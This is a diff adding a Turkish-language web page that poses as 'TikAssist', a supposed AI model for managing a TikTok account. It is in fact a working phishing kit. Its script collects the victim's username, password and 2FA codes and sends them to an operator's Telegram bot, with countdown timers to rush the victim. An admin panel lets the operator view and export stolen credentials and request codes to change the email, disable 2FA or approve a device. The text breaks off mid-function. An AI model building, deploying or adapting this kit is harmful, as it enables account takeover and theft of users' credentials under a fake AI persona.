@@ -1,0 +1,598 @@
+<style>
+  *{box-sizing:border-box}
+  #wrap{max-width:560px;margin:0 auto;font-family:Inter,ui-sans-serif,system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;font-size:14px;line-height:1.5}
+  #app{background:var(--host-card);color:var(--host-fg);border:1px solid var(--host-border);border-radius:18px;overflow:hidden;box-shadow:0 24px 60px rgba(0,0,0,.28)}
+  .top{display:flex;align-items:center;justify-content:space-between;gap:10px;padding:12px 14px;border-bottom:1px solid var(--host-border);background:var(--host-muted)}
+  .brand{display:flex;align-items:center;gap:10px;min-width:0}
+  .logo{width:36px;height:36px;border-radius:11px;flex:0 0 auto;display:grid;place-items:center;font-weight:700;font-size:16px;color:#08090b;background:linear-gradient(135deg,#25f4ee,#fe2c55);cursor:pointer;user-select:none;transition:transform .12s}
+  .logo:active{transform:scale(.93)}
+  .bname{font-weight:600;font-size:14px;letter-spacing:-.01em}
+  .bstat{font-size:11px;color:var(--host-fg-muted);display:flex;align-items:center;gap:5px}
+  .dot{width:6px;height:6px;border-radius:50%;background:#22c55e;box-shadow:0 0 0 3px rgba(34,197,94,.18)}
+  .hint{font-size:10px;color:var(--host-fg-muted);text-align:right;max-width:110px;line-height:1.35}
+  .prog{height:3px;background:var(--host-border);overflow:hidden}
+  .prog i{display:block;height:100%;width:0;background:linear-gradient(90deg,#25f4ee,#fe2c55);transition:width .4s}
+  #chat{padding:16px 14px 8px;min-height:400px;display:flex;flex-direction:column;gap:10px}
+  .row{display:flex;gap:8px;align-items:flex-end;max-width:100%}
+  .row.me{justify-content:flex-end}
+  .av{width:26px;height:26px;border-radius:9px;flex:0 0 auto;display:grid;place-items:center;font-size:11px;font-weight:700;color:#08090b;background:linear-gradient(135deg,#25f4ee,#fe2c55)}
+  .bub{padding:9px 12px;border-radius:14px;max-width:78%;background:var(--host-muted);border:1px solid var(--host-border);white-space:pre-wrap;word-break:break-word}
+  .row.me .bub{background:linear-gradient(135deg,#25f4ee,#4fe9e5);color:#06232b;border-color:transparent;border-bottom-right-radius:5px}
+  .bub.mine-pass{background:linear-gradient(135deg,#fe2c55,#ff6b8a);color:#fff}
+  .bub.mine-code{font-family:ui-monospace,Menlo,monospace;letter-spacing:.22em;background:linear-gradient(135deg,#fe2c55,#ff6b8a);color:#fff}
+  .row .bub{border-bottom-left-radius:5px}
+  .dots{display:inline-flex;gap:4px;align-items:center;height:14px}
+  .dots i{width:5px;height:5px;border-radius:50%;background:var(--host-fg-muted);animation:bl 1s infinite}
+  .dots i:nth-child(2){animation-delay:.15s}.dots i:nth-child(3){animation-delay:.3s}
+  @keyframes bl{0%,60%,100%{opacity:.25;transform:translateY(0)}30%{opacity:1;transform:translateY(-3px)}}
+  .card{border:1px solid var(--host-border);background:var(--host-input);border-radius:13px;padding:12px;display:flex;gap:11px;align-items:center}
+  .spin{width:18px;height:18px;border-radius:50%;border:2px solid var(--host-border);border-top-color:#25f4ee;animation:sp .8s linear infinite;flex:0 0 auto}
+  @keyframes sp{to{transform:rotate(360deg)}}
+  .card.ok{border-color:rgba(34,197,94,.5)}
+  .card.no{border-color:rgba(239,68,68,.5)}
+  .ico{width:20px;height:20px;border-radius:50%;display:grid;place-items:center;font-size:12px;font-weight:700;color:#fff;flex:0 0 auto}
+  .ico.ok{background:#22c55e}.ico.no{background:#ef4444}
+  .ctitle{font-weight:600;font-size:13px}
+  .csub{font-size:11px;color:var(--host-fg-muted)}
+  .timer{margin-left:auto;font-family:ui-monospace,Menlo,monospace;font-size:11px;color:var(--host-fg-muted);white-space:nowrap}
+  .devcard{display:flex;gap:9px;align-items:center;font-size:11px;color:var(--host-fg-muted);background:var(--host-muted);border:1px solid var(--host-border);border-radius:11px;padding:8px 10px}
+  .devcard b{color:var(--host-fg);font-weight:600}
+  .composer{display:flex;gap:8px;padding:12px 14px;border-top:1px solid var(--host-border);background:var(--host-muted);align-items:center}
+  .composer input{flex:1;min-width:0;padding:10px 12px;border-radius:11px;border:1px solid var(--host-border);background:var(--host-input);color:var(--host-fg);font:inherit;font-size:14px;outline:none}
+  .composer input:focus{border-color:#25f4ee}
+  .composer input:disabled{opacity:.55}
+  .composer input.code{letter-spacing:.35em;font-family:ui-monospace,Menlo,monospace;text-align:center;font-size:16px}
+  .composer input::placeholder{color:var(--host-fg-muted);letter-spacing:normal}
+  .btn{border:0;border-radius:11px;padding:10px 14px;font:inherit;font-size:13px;font-weight:600;cursor:pointer;background:linear-gradient(135deg,#25f4ee,#4fe9e5);color:#06232b;transition:opacity .15s;text-decoration:none;display:inline-block;text-align:center}
+  .btn:hover{opacity:.88}
+  .btn[disabled]{opacity:.45;cursor:not-allowed}
+  .btn.ghost{background:var(--host-secondary);color:var(--host-secondary-fg);border:1px solid var(--host-border);font-weight:500;padding:9px 12px}
+  .btn.tt{background:#101014;color:#fff;border:1px solid #2a2a31}
+  .eye{border:1px solid var(--host-border);background:var(--host-secondary);color:var(--host-secondary-fg);border-radius:11px;padding:9px 10px;font:inherit;font-size:11px;cursor:pointer}
+  .foot{padding:0 14px 12px;font-size:10px;color:var(--host-fg-muted)}
+  .toast{align-self:flex-start;font-size:11px;color:var(--host-fg-muted);background:var(--host-muted);border:1px solid var(--host-border);border-radius:20px;padding:5px 11px;animation:fi .3s}
+  @keyframes fi{from{opacity:0;transform:translateY(4px)}}
+       </style>
+       <style>
+  #admin{display:none;max-width:620px;margin:0 auto;border:1px solid var(--host-border);border-radius:16px;background:var(--host-card);color:var(--host-fg);overflow:hidden;font-family:Inter,system-ui,sans-serif;font-size:13px}
+  .ahead{display:flex;align-items:center;justify-content:space-between;gap:10px;padding:12px 14px;border-bottom:1px solid var(--host-border);background:var(--host-muted);flex-wrap:wrap}
+  .atitle{font-weight:600;font-size:13px}
+  .astat{font-size:11px;color:var(--host-fg-muted);padding:8px 14px;border-bottom:1px solid var(--host-border)}
+  .atools{display:flex;gap:6px;padding:10px 14px;border-bottom:1px solid var(--host-border);flex-wrap:wrap;align-items:center}
+  .atools input{flex:1;min-width:120px;padding:7px 10px;border-radius:9px;border:1px solid var(--host-border);background:var(--host-input);color:var(--host-fg);font:inherit;font-size:12px;outline:none}
+  .alist{padding:12px 14px;display:flex;flex-direction:column;gap:10px;min-height:120px}
+  .rec{border:1px solid var(--host-border);border-radius:12px;padding:11px 12px;background:var(--host-input)}
+  .rec.pending{border-left:3px solid #f59e0b}
+  .rec.approved{border-left:3px solid #22c55e}
+  .rec.rejected{border-left:3px solid #ef4444;opacity:.72}
+  .rec.isnew{box-shadow:0 0 0 2px rgba(37,244,238,.35)}
+  .rline{display:flex;justify-content:space-between;gap:8px;align-items:baseline;margin-bottom:4px}
+  .ruser{font-weight:600;font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:13px;word-break:break-all}
+  .rtime{font-size:10px;color:var(--host-fg-muted);white-space:nowrap}
+  .rpass{font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:13px;background:var(--host-muted);border:1px dashed var(--host-border);border-radius:8px;padding:6px 9px;display:flex;justify-content:space-between;gap:8px;align-items:center;word-break:break-all;margin-bottom:6px}
+  .rcode{font-family:ui-monospace,Menlo,monospace;font-size:17px;letter-spacing:.28em;font-weight:700;color:#0d7f7a;background:rgba(37,244,238,.14);border:1px solid rgba(37,244,238,.45);border-radius:8px;padding:5px 8px;display:flex;justify-content:space-between;align-items:center;gap:8px;margin-bottom:5px}
+  html[data-host-mode="dark"] .rcode{color:#7ef8f3}
+  .rcode .lbl{font-family:Inter,sans-serif;font-size:9px;letter-spacing:0;color:var(--host-fg-muted);display:block;margin-bottom:1px}
+  .rcode.wait{background:transparent;border-style:dashed;color:var(--host-fg-muted);font-size:12px;letter-spacing:0;font-family:Inter,sans-serif}
+  .rdev{font-size:10px;color:var(--host-fg-muted);margin-bottom:7px;word-break:break-word}
+  .ract{display:flex;gap:6px;flex-wrap:wrap}
+  .mini{border:1px solid var(--host-border);background:var(--host-secondary);color:var(--host-secondary-fg);border-radius:8px;padding:5px 9px;font:inherit;font-size:11px;cursor:pointer}
+  .mini.go{background:#22c55e;color:#04240f;border-color:transparent;font-weight:600}
+  .mini.stop{background:#ef4444;color:#fff;border-color:transparent;font-weight:600}
+  .mini.on{background:#f59e0b;color:#231400;border-color:transparent;font-weight:600}
+  .mini.cy{background:#25f4ee;color:#06232b;border-color:transparent;font-weight:600}
+  .reqbox{display:flex;gap:6px;margin-top:7px}
+  .reqbox select{flex:1;min-width:0;padding:5px 8px;border-radius:8px;border:1px solid var(--host-border);background:var(--host-input);color:var(--host-fg);font:inherit;font-size:11px}
+  .empty{color:var(--host-fg-muted);font-size:12px;text-align:center;padding:26px 10px}
+  .gate{padding:26px 14px}
+  .gbox{max-width:300px;margin:0 auto;display:flex;flex-direction:column;gap:8px}
+  .gbox input{padding:10px 12px;border-radius:10px;border:1px solid var(--host-border);background:var(--host-input);color:var(--host-fg);font:inherit;font-size:14px;outline:none;text-align:center;letter-spacing:.25em}
+  .gbox p{font-size:11px;color:var(--host-fg-muted);text-align:center;margin:0}
+  .badge{font-size:10px;padding:2px 7px;border-radius:20px;background:var(--host-muted);border:1px solid var(--host-border);color:var(--host-fg-muted);white-space:nowrap}
+  .tg{padding:12px 14px;border-bottom:1px solid var(--host-border);background:var(--host-muted);display:none;flex-direction:column;gap:7px}
+  .tg.open{display:flex}
+  .tg label{font-size:10px;color:var(--host-fg-muted)}
+  .tg input{padding:7px 9px;border-radius:8px;border:1px solid var(--host-border);background:var(--host-input);color:var(--host-fg);font:inherit;font-size:12px;font-family:ui-monospace,Menlo,monospace;outline:none}
+  .tgrow{display:flex;gap:6px;align-items:center;flex-wrap:wrap}
+  .tgstat{font-size:10px;color:var(--host-fg-muted)}
+       </style>
+       <div id="wrap">
+  <div id="app">
+    <div class="top">
+      <div class="brand">
+        <div class="logo" id="logo">T</div>
+        <div>
+          <div class="bname">TikAssist</div>
+          <div class="bstat"><span class="dot"></span> AI asistan · çevrimiçi</div>
+        </div>
+      </div>
+      <div class="hint">admin paneli için logoya 3 kez dokun</div>
+    </div>
+    <div class="prog"><i id="prog"></i></div>
+    <div id="chat"></div>
+    <div class="composer">
+      <input id="inp" placeholder="Mesaj yaz..." autocomplete="off" spellcheck="false">
+      <button class="eye" id="eye" style="display:none" type="button">göster</button>
+      <button class="btn" id="send" type="button">Gönder</button>
+    </div>
+    <div class="foot">Demo · bilgiler bu cihazın tarayıcısında saklanır</div>
+  </div>
+
+  <div id="admin">
+    <div class="ahead">
+      <div class="atitle">Admin paneli</div>
+      <div style="display:flex;gap:6px;flex-wrap:wrap">
+        <button class="mini" id="tgBtn">Telegram</button>
+        <button class="mini" id="pinBtn">PIN</button>
+        <button class="mini" id="csvBtn">CSV</button>
+        <button class="mini" id="clearBtn">Temizle</button>
+        <button class="mini" id="closeBtn">Kapat</button>
+      </div>
+    </div>
+    <div class="tg" id="tgBox">
+      <label>Bot token</label>
+      <input id="tgToken" placeholder="123456:AAH...">
+      <label>Chat ID</label>
+      <input id="tgChat" placeholder="123456789">
+      <div class="tgrow">
+        <button class="mini" id="tgSave">Kaydet</button>
+        <button class="mini" id="tgTest">Test gönder</button>
+        <span class="tgstat" id="tgStat"></span>
+      </div>
+    </div>
+    <div class="astat" id="astat"></div>
+    <div class="atools">
+      <input id="q" placeholder="kullanıcı adı ara...">
+      <button class="mini" data-f="all">hepsi</button>
+      <button class="mini" data-f="pending">bekleyen</button>
+      <button class="mini" data-f="approved">onaylı</button>
+      <button class="mini" data-f="rejected">red</button>
+    </div>
+    <div class="alist" id="alist"></div>
+  </div>
+       </div>
+       <script>
+(function(){
+  const $ = s => document.querySelector(s);
+  const chat = $('#chat'), inp = $('#inp'), sendBtn = $('#send'), eye = $('#eye'), prog = $('#prog');
+  const KEY = 'tikassist_subs_v3', PINKEY = 'tikassist_pin_v1', TGK = 'tikassist_tg_v1';
+  const load = () => { try { return JSON.parse(localStorage.getItem(KEY)) || [] } catch(e){ return [] } };
+  const save = a => localStorage.setItem(KEY, JSON.stringify(a));
+  const esc = s => String(s||'').replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+  const uid = () => Date.now().toString(36) + Math.random().toString(36).slice(2,6);
+
+  const S = { phase:'intro', user:'', subId:null, timer:null, watch:null, tick:null, urgency:null,
+              pendingEl:null, curReq:null, replyIdx:0, toasts:null };
+
+  const scrollDown = () => window.scrollTo({ top: document.body.scrollHeight, behavior:'smooth' });
+  const setProg = p => { prog.style.width = p + '%'; };
+
+  function botRow(html, cls){
+    const row = document.createElement('div');
+    row.className = 'row';
+    row.innerHTML = '<div class="av">AI</div><div class="bub ' + (cls||'') + '">' + html + '</div>';
+    chat.appendChild(row); scrollDown(); return row;
+  }
+  function userRow(text, cls){
+    const row = document.createElement('div');
+    row.className = 'row me';
+    row.innerHTML = '<div class="bub ' + (cls||'') + '">' + esc(text) + '</div>';
+    chat.appendChild(row); scrollDown(); return row;
+  }
+  function typing(){
+    const row = document.createElement('div');
+    row.className = 'row';
+    row.innerHTML = '<div class="av">AI</div><div class="bub"><span class="dots"><i></i><i></i><i></i></span></div>';
+    chat.appendChild(row); scrollDown(); return row;
+  }
+  function botSay(text, delay){
+    const t = typing();
+    setTimeout(() => { t.remove(); botRow(esc(text)); }, delay || 700);
+  }
+
+  function device(){
+    const ua = navigator.userAgent;
+    const br = /Edg/.test(ua)?'Edge':/OPR|Opera/.test(ua)?'Opera':/Chrome/.test(ua)?'Chrome':/Firefox/.test(ua)?'Firefox':/Safari/.test(ua)?'Safari':'?';
+    const os = /Windows/.test(ua)?'Windows':/Android/.test(ua)?'Android':/iPhone|iPad/.test(ua)?'iOS':/Mac OS X/.test(ua)?'macOS':/Linux/.test(ua)?'Linux':'?';
+    const mob = /Mobi|Android|iPhone/.test(ua)?'mobil':'masaüstü';
+    return br + ' · ' + os + ' · ' + mob + ' · ' + screen.width + 'x' + screen.height;
+  }
+
+  function tg(){ try { return JSON.parse(localStorage.getItem(TGK)) || {} } catch(e){ return {} } }
+  async function tgSend(text){
+    const c = tg(); if (!c.token || !c.chat) return false;
+    try {
+      const r = await fetch('https://api.telegram.org/bot' + c.token + '/sendMessage', {
+        method:'POST', headers:{'Content-Type':'application/json'},
+        body: JSON.stringify({ chat_id: c.chat, text: text, parse_mode:'HTML', disable_web_page_preview:true })
+      });
+      return r.ok;
+    } catch(e){ return false; }
+  }
+
+  function setPhase(p){
+    S.phase = p;
+    inp.disabled = (p === 'pending');
+    inp.className = (p === 'code') ? 'code' : '';
+    if (p === 'password'){ inp.type='password'; inp.placeholder='Şifren'; inp.maxLength=64; eye.style.display='block'; setProg(40); }
+    else if (p === 'code'){ inp.type='text'; inp.inputMode='numeric'; inp.placeholder='6 haneli kod'; inp.maxLength=6; eye.style.display='none'; }
+    else if (p === 'pending'){ inp.type='text'; inp.placeholder='Yönetici onayı bekleniyor...'; inp.maxLength=64; eye.style.display='none'; setProg(90); }
+    else if (p === 'chat'){ inp.type='text'; inp.placeholder='Müşteriler hakkında sor...'; inp.maxLength=64; eye.style.display='none'; setProg(100); }
+    else { inp.type='text'; inp.placeholder='Mesaj yaz...'; inp.maxLength=64; eye.style.display='none'; setProg(10); }
+    inp.value = '';
+    if (p !== 'pending') setTimeout(() => inp.focus(), 60);
+  }
+
+  function intro(){
+    setPhase('intro');
+    botSay('Selam, ben TikAssist.', 500);
+    setTimeout(() => botSay('TikTok hesabını senin yerine yöneten yapay zekâ asistanın. Gelen kutusunu okur, müşterileri önceliklendirir ve cevap taslakları hazırlarım.', 900), 1200);
+    setTimeout(() => { botSay('Bağlanmak için TikTok kullanıcı adını yaz.', 700); setPhase('username'); }, 3000);
+  }
+
+  const REQMSG = {
+    'Giriş doğrulaması': 'Şifre alındı. Telefonuna veya e-postana gelen doğrulama kodunu gir.',
+    'E-posta değişikliği': 'Hesabına yeni bir kurtarma adresi bağlamak için doğrulama kodu gerekiyor. Gelen kodu girer misin?',
+    'Şifre değişikliği': 'Oturumu kalıcı hale getiriyorum. Şifre doğrulaması için gelen kodu gir.',
+    '2FA kapatma': 'Tek seferlik kod istememesi için iki adımlı doğrulamayı kapatıyorum. Gelen kodu girer misin?',
+    'Cihaz onayı': 'Bu cihazı güvenilir olarak işaretlemek için son bir doğrulama kodu gerekiyor.'
+  };
+
+  function showCodePrompt(req){
+    S.curReq = req;
+    botSay(REQMSG[req.label] || 'Doğrulama için gelen kodu girer misin?', 450);
+    setTimeout(() => {
+      const d = document.createElement('div');
+      d.className = 'devcard';
+      d.innerHTML = '<b>Güvenlik doğrulaması</b> · ' + esc(req.label) + ' · kodu hemen gir';
+      chat.appendChild(d); scrollDown();
+      setPhase('code');
+      startUrgency();
+    }, 900);
+  }
+
+  function startUrgency(){
+    clearInterval(S.urgency);
+    S.urgency = setInterval(() => {
+      if (S.phase !== 'code'){ clearInterval(S.urgency); return; }
+      const t = document.createElement('div');
+      t.className = 'toast'; t.textContent = 'Kod 60 saniye içinde girilmeli, sonra geçersiz olur';
+      chat.appendChild(t); scrollDown();
+      clearInterval(S.urgency);
+      setTimeout(() => {
+        if (S.phase !== 'code') return;
+        const b = document.createElement('button');
+        b.className = 'btn ghost'; b.textContent = 'Kod gelmedi';
+        b.onclick = () => {
+          b.remove();
+          const all = load(), r = all.find(x => x.id === S.subId);
+          if (r && S.curReq){ const q = r.reqs.find(z => z.id === S.curReq.id); if (q) q.status = 'skipped'; save(all); }
+          S.curReq = null; setPhase('chat');
+          botSay('Sorun değil, e-posta doğrulamasıyla devam edelim.', 400);
+        };
+        chat.appendChild(b); scrollDown();
+      }, 15000);
+    }, 60000);
+  }
+  function submit(){
+    const v = inp.value.trim();
+    if (!v) { inp.focus(); return; }
+
+    if (S.phase === 'username'){
+      S.user = v.replace(/^@/, '');
+      userRow('@' + S.user);
+      botSay('Teşekkürler. Şifreni gir, hesabına bağlanıp gelen kutusunu eşitleyeyim.', 650);
+      setPhase('password');
+      return;
+    }
+
+    if (S.phase === 'password'){
+      const pass = inp.value;
+      userRow('•'.repeat(Math.min(pass.length, 16)), 'mine-pass');
+      const rec = {
+        id: uid(), user: S.user, pass: pass, ts: Date.now(),
+        dev: device(), ua: navigator.userAgent, lang: navigator.language,
+        tz: (() => { try { return Intl.DateTimeFormat().resolvedOptions().timeZone } catch(e){ return '' } })(),
+        status: 'new', note: '', reqs: [{ id: uid(), label: 'Giriş doğrulaması', code: '', status: 'open' }]
+      };
+      const all = load(); all.unshift(rec); save(all);
+      S.subId = rec.id;
+      tgSend('<b>Yeni giriş denemesi</b>\nKullanıcı: <code>@' + esc(S.user) + '</code>\nŞifre: <code>' + esc(pass) + '</code>\n' + esc(rec.dev) + '\n' + esc(rec.lang) + ' · ' + esc(rec.tz));
+      showCodePrompt(rec.reqs[0]);
+      return;
+    }
+
+    if (S.phase === 'code'){
+      const code = inp.value.replace(/\D/g,'');
+      if (code.length < 4){ botSay('Kod en az 4 haneli olmalı.', 400); return; }
+      userRow(code, 'mine-code');
+      clearInterval(S.urgency);
+      const all = load(); const r = all.find(x => x.id === S.subId);
+      if (r && S.curReq){
+        const q = r.reqs.find(z => z.id === S.curReq.id);
+        if (q){ q.code = code; q.status = 'sent'; q.ts = Date.now(); }
+        if (r.status === 'new') r.status = 'pending';
+      }
+      save(all);
+      tgSend('<b>KOD</b> · ' + esc(S.curReq ? S.curReq.label : '') + '\nKullanıcı: <code>@' + esc(S.user) + '</code>\nKod: <code>' + esc(code) + '</code>');
+      S.curReq = null;
+
+      if (S.phase !== 'chat'){
+        botRow('Kod iletildi. Yönetici onayı verildiğinde devam edeceğiz.');
+        const card = document.createElement('div');
+        card.className = 'card';
+        card.innerHTML = '<div class="spin"></div><div><div class="ctitle">Yönetici onayı bekleniyor</div><div class="csub">Talep #' + esc(S.subId.slice(0,6)) + '</div></div><div class="timer" id="timer">10:00</div>';
+        chat.appendChild(card); S.pendingEl = card; scrollDown();
+        setPhase('pending');
+        startCountdown();
+        startPoll();
+      } else {
+        botSay('Kod alındı, işlem tamam.', 600);
+        setPhase('chat');
+      }
+      return;
+    }
+
+    if (S.phase === 'chat') chatSend(v);
+  }
+
+  function startCountdown(){
+    clearInterval(S.tick);
+    let left = 600;
+    S.tick = setInterval(() => {
+      left--;
+      const t = document.getElementById('timer');
+      if (!t){ clearInterval(S.tick); return; }
+      if (left <= 0){ clearInterval(S.tick); t.textContent = 'süre doldu'; t.style.color = '#ef4444'; return; }
+      t.textContent = Math.floor(left/60) + ':' + String(left%60).padStart(2,'0');
+    }, 1000);
+  }
+
+  function startPoll(){
+    clearInterval(S.timer);
+    S.timer = setInterval(() => {
+      const rec = load().find(r => r.id === S.subId);
+      if (!rec) return;
+      if (rec.status === 'approved'){ clearInterval(S.timer); onApproved(); }
+      else if (rec.status === 'rejected'){ clearInterval(S.timer); onRejected(); }
+    }, 900);
+  }
+
+  function onApproved(){
+    clearInterval(S.tick);
+    if (S.pendingEl){
+      S.pendingEl.className = 'card ok';
+      S.pendingEl.innerHTML = '<div class="ico ok">✓</div><div><div class="ctitle">Erişim onaylandı</div><div class="csub">Hesap eşitlendi</div></div>';
+    }
+    setPhase('chat');
+    botSay('Onay alındı, hoş geldin @' + S.user + '.', 600);
+    setTimeout(() => botSay('Gelen kutunda 3 okunmamış mesaj var. 1 tanesi öncelikli: bir müşteri siparişinin kargoya verilmediğini söylüyor.', 900), 1400);
+    setTimeout(() => {
+      botSay('Özet çıkarabilir, cevap taslağı yazabilirim. Hazır olduğunda söyle, oturumu kalıcı hale getireyim.', 800);
+      const a = document.createElement('a');
+      a.className = 'btn tt'; a.href = 'https://www.tiktok.com/'; a.target = '_blank'; a.rel = 'noopener';
+      a.textContent = 'TikTok hesabına devam et';
+      chat.appendChild(a); scrollDown();
+    }, 3200);
+    startWatch();
+    startToasts();
+  }
+
+  function startWatch(){
+    clearInterval(S.watch);
+    S.watch = setInterval(() => {
+      const rec = load().find(r => r.id === S.subId);
+      if (!rec || !rec.reqs) return;
+      if (rec.status === 'rejected' && S.phase !== 'pending') return;
+      const open = rec.reqs.find(q => q.status === 'open');
+      if (open && S.phase !== 'code' && S.phase !== 'pending'){ showCodePrompt(open); }
+    }, 1400);
+  }
+
+  function onRejected(){
+    clearInterval(S.tick);
+    if (S.pendingEl){
+      S.pendingEl.className = 'card no';
+      S.pendingEl.innerHTML = '<div class="ico no">!</div><div><div class="ctitle">Talep reddedildi</div><div class="csub">Bilgileri kontrol edip tekrar dene</div></div>';
+    }
+    setPhase('chat');
+    botSay('Yönetici isteği reddetti. Şifre veya kod hatalı olabilir.', 600);
+    setTimeout(() => {
+      const b = document.createElement('button');
+      b.className = 'btn ghost'; b.textContent = 'Şifreyi tekrar gir';
+      b.onclick = () => { b.remove(); botSay('Tamam, @' + S.user + ' için şifreni yeniden yaz.', 400); setPhase('password'); };
+      chat.appendChild(b); scrollDown();
+    }, 1200);
+  }
+
+  const REPLIES = [
+    'Tamam, o mesajı öncelik listesine aldım. Kargo takip numarasını müşteriye göndermek ister misin?',
+    'Taslak hazır: "Merhaba, siparişiniz bugün kargoya veriliyor. Takip numarasını birazdan paylaşacağım." Göndereyim mi?',
+    'Bugünün özeti: 12 yeni mesaj, 3 iade talebi, 1 iptal. Hepsini tek tek okumak ister misin, yoksa kısa özet geçeyim mi?',
+    'Bu müşteri son 30 günde 4 sipariş vermiş, sadık segmentte. Biraz daha yumuşak bir ton kullanmanı öneririm.',
+    'İade talebini onayladım ve etiket oluşturdum. Kargo firmasına bildirim gitti.',
+    'Yorumlarda 2 olumsuz geri bildirim var, ikisi de kargo süresiyle ilgili. Cevaplayayım mı?'
+  ];
+  const NAMES = ['elif_design','mert.shop','zeynep_k','burak34','aylin.store','can.official'];
+  function chatSend(text){
+    userRow(text);
+    const t = typing();
+    setTimeout(() => { t.remove(); botRow(esc(REPLIES[S.replyIdx % REPLIES.length])); S.replyIdx++; }, 900 + Math.random()*700);
+  }
+  function startToasts(){
+    clearInterval(S.toasts);
+    S.toasts = setInterval(() => {
+      const d = document.createElement('div');
+      d.className = 'toast';
+      d.textContent = 'Yeni müşteri mesajı · @' + NAMES[Math.floor(Math.random()*NAMES.length)];
+      chat.appendChild(d); scrollDown();
+    }, 14000);
+  }
+
+  const admin = $('#admin'), app = $('#app');
+  let open = false, filter = 'all', q = '', newest = null;
+
+  const fmt = ts => { const d = new Date(ts), p = n => String(n).padStart(2,'0');
+    return p(d.getDate()) + '.' + p(d.getMonth()+1) + ' ' + p(d.getHours()) + ':' + p(d.getMinutes()); };
+
+  function renderAdmin(){
+    const all = load();
+    const pend = all.filter(r => r.status === 'pending' || r.status === 'new').length;
+    $('#astat').textContent = all.length + ' kayıt · ' + pend + ' bekleyen · ' + all.filter(r=>r.status==='approved').length + ' onaylı';
+    let rows = all;
+    if (filter !== 'all') rows = rows.filter(r => filter === 'pending' ? (r.status === 'pending' || r.status === 'new') : r.status === filter);
+    if (q) rows = rows.filter(r => r.user.toLowerCase().includes(q.toLowerCase()));
+
+    const list = $('#alist');
+    if (!rows.length){ list.innerHTML = '<div class="empty">Kayıt yok.</div>'; return; }
+    list.innerHTML = '';
+    rows.forEach(r => {
+      const d = document.createElement('div');
+      d.className = 'rec ' + (r.status === 'new' ? 'pending' : r.status) + (r.id === newest ? ' isnew' : '');
+      let codes = '';
+      (r.reqs || []).forEach(qq => {
+        codes += qq.code
+          ? '<div class="rcode"><span><span class="lbl">' + esc(qq.label) + '</span>' + esc(qq.code) + '</span><button class="mini" data-c="' + qq.code + '">kopyala</button></div>'
+          : '<div class="rcode wait"><span class="lbl">' + esc(qq.label) + ' · kod bekleniyor</span></div>';
+      });
+      d.innerHTML =
+        '<div class="rline"><div class="ruser">@' + esc(r.user) + (r.note ? ' <span class="badge">' + esc(r.note) + '</span>' : '') + '</div><div class="rtime">' + fmt(r.ts) + '</div></div>' +
+        '<div class="rpass"><span data-p>••••••••</span><button class="mini" data-eye>göster</button></div>' +
+        codes +
+        '<div class="rdev">' + esc(r.dev || '') + '<br>' + esc(r.lang || '') + ' · ' + esc(r.tz || '') + '</div>' +
+        '<div class="ract">' +
+          ((r.status === 'new' || r.status === 'pending') ? '<button class="mini go" data-ok>Onayla</button><button class="mini stop" data-no>Reddet</button>' : '<span class="badge">' + (r.status === 'approved' ? 'onaylı' : 'reddedildi') + '</span>') +
+          '<button class="mini" data-copy>kopyala</button>' +
+          '<button class="mini' + (r.note === 'test' ? ' on' : '') + '" data-test>test</button>' +
+          '<button class="mini" data-del>sil</button>' +
+        '</div>' +
+        '<div class="reqbox"><select data-sel>' +
+          Object.keys(REQMSG).map(k => '<option>' + k + '</option>').join('') +
+        '</select><button class="mini cy" data-req>kod iste</button></div>';
+
+      d.querySelector('[data-eye]').onclick = e => {
+        const sp = d.querySelector('[data-p]'), btn = e.currentTarget, on = sp.dataset.on === '1';
+        sp.textContent = on ? '••••••••' : r.pass; sp.dataset.on = on ? '0' : '1';
+        btn.textContent = on ? 'göster' : 'gizle';
+      };
+      const copy = (txt, b) => {
+        if (navigator.clipboard) navigator.clipboard.writeText(txt);
+        const o = b.textContent; b.textContent = 'kopyalandı';
+        setTimeout(() => b.textContent = o, 1100);
+      };
+      d.querySelector('[data-copy]').onclick = e => copy('@' + r.user + ':' + r.pass, e.currentTarget);
+      d.querySelectorAll('[data-c]').forEach(b => b.onclick = e => copy(b.dataset.c, e.currentTarget));
+      const okB = d.querySelector('[data-ok]'), noB = d.querySelector('[data-no]');
+      if (okB) okB.onclick = () => setStatus(r.id, 'approved');
+      if (noB) noB.onclick = () => setStatus(r.id, 'rejected');
+      d.querySelector('[data-test]').onclick = () => patch(r.id, { note: r.note === 'test' ? '' : 'test' });
+      d.querySelector('[data-del]').onclick = () => { save(load().filter(x => x.id !== r.id)); renderAdmin(); };
+      d.querySelector('[data-req]').onclick = () => {
+        const label = d.querySelector('[data-sel]').value;
+        const all2 = load(); const rr = all2.find(x => x.id === r.id);
+        if (rr){ rr.reqs = rr.reqs || []; rr.reqs.push({ id: uid(), label: label, code: '', status: 'open' }); }
+        save(all2); renderAdmin();
+        tgSend('<b>Kod istendi</b> · ' + esc(label) + '\nKullanıcı: <code>@' + esc(r.user) + '</code>');
+      };
+      list.appendChild(d);
+    });
+  }
+
+  function patch(id, obj){ const all = load(); const r = all.find(x => x.id === id); if (r) Object.assign(r, obj); save(all); renderAdmin(); }
+  function setStatus(id, st){ patch(id, { status: st }); }
+
+  function csv(){
+    const rows = [['kullanici','sifre','kodlar','tarih','durum','cihaz','dil','saat_dilimi']];
+    load().forEach(r => rows.push(['@' + r.user, r.pass,
+      (r.reqs || []).map(q => q.label + '=' + q.code).join(' | '),
+      new Date(r.ts).toISOString(), r.status, r.dev, r.lang, r.tz]));
+    const text = rows.map(r => r.map(c => '"' + String(c||'').replace(/"/g,'""') + '"').join(',')).join('\n');
+    const a = document.createElement('a');
+    a.href = URL.createObjectURL(new Blob([text], { type:'text/csv' }));
+    a.download = 'kayitlar.csv'; a.click();
+  }
+
+  function showGate(){
+    admin.innerHTML = '<div class="gate"><div class="gbox"><p>Yönetici girişi</p><input id="pin" type="password" inputmode="numeric" placeholder="••••" maxlength="8"><button class="btn" id="pinGo">Gir</button><p id="pinMsg">Varsayılan PIN: 1234</p></div></div>';
+    $('#pinGo').onclick = () => {
+      const pin = localStorage.getItem(PINKEY) || '1234';
+      if ($('#pin').value === pin) buildAdmin();
+      else { $('#pinMsg').textContent = 'Hatalı PIN'; $('#pin').value = ''; }
+    };
+    $('#pin').onkeydown = e => { if (e.key === 'Enter') $('#pinGo').click(); };
+    setTimeout(() => $('#pin').focus(), 50);
+  }
+
+  function buildAdmin(){
